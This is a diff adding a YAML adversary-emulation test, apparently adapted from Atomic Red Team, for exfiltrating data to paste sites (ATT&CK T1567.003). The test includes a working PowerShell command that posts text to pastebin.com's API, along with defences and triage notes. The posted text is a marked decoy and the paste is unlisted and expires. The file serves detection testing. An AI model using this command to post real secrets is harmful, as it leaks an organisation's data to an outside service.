@@ -1,0 +1,63 @@
+attack_technique: T1567.003
+display_name: 'Exfiltration Over Web Service: Exfiltration to Text Storage Sites'
+tactics:
+  - exfiltration
+description: Adversaries post stolen data to text storage sites (Pastebin, paste.ee, GitHub gists) that are rarely
+  blocked.
+defenses:
+  - Blocking paste sites the organisation does not use.
+  - DLP on uploads to them.
+tests:
+  - id: 35971b6b-e00f-45c8-a67f-d599d7efc74d
+    name: Decoy text posted to pastebin.com through its API
+    description: Posts text to pastebin.com through its paste API, the way stolen secrets are dropped on text storage
+      sites.
+    source:
+      type: art
+      art_guid: c2e8ab6e-431e-460a-a2aa-3bc6a32022e3
+      art_name: Exfiltrate data with HTTP POST to text storage sites - pastebin.com (Windows)
+      changes: Uses your own Pastebin developer key from SIMTEST_PASTEBIN_API_KEY (ART ships a shared key); the paste
+        is unlisted and expires after 10 minutes, since the API cannot delete it without a user login; the text is
+        a marked decoy; success checks Pastebin returned a paste URL.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      content:
+        description: Text posted.
+        type: string
+        default: 'SimTest decoy: secrets, api keys, passwords...'
+      api_url:
+        description: Paste API endpoint.
+        type: url
+        default: https://pastebin.com/api/api_post.php
+    dependencies:
+      - check: if ($env:SIMTEST_PASTEBIN_API_KEY) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: SIMTEST_PASTEBIN_API_KEY holds your Pastebin developer key
+    execute:
+      shell: powershell
+      command: |
+        $postData = @{ api_dev_key = $env:SIMTEST_PASTEBIN_API_KEY; api_option = "paste"; api_paste_code = "#{content}"; api_paste_private = "1"; api_paste_expire_date = "10M"; api_paste_name = "SimTest T1567.003" }
+        try { $response = Invoke-RestMethod -Uri "#{api_url}" -Method Post -Body $postData -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+        Write-Output "Paste URL (unlisted, expires in 10 minutes): $response"
+        if ("$response" -notmatch "^https://pastebin.com/") { exit 1 }
+        exit 0
+    success_criteria: Pastebin returns the URL of the new paste.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: POSTs to pastebin.com/api/api_post.php and similar paste APIs from scripts or servers, especially with
+        large bodies.
+      false_positives: Developers use paste sites from browsers; API posts from endpoints are unusual.
+    references:
+      - https://attack.mitre.org/techniques/T1567/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.003/T1567.003.yaml
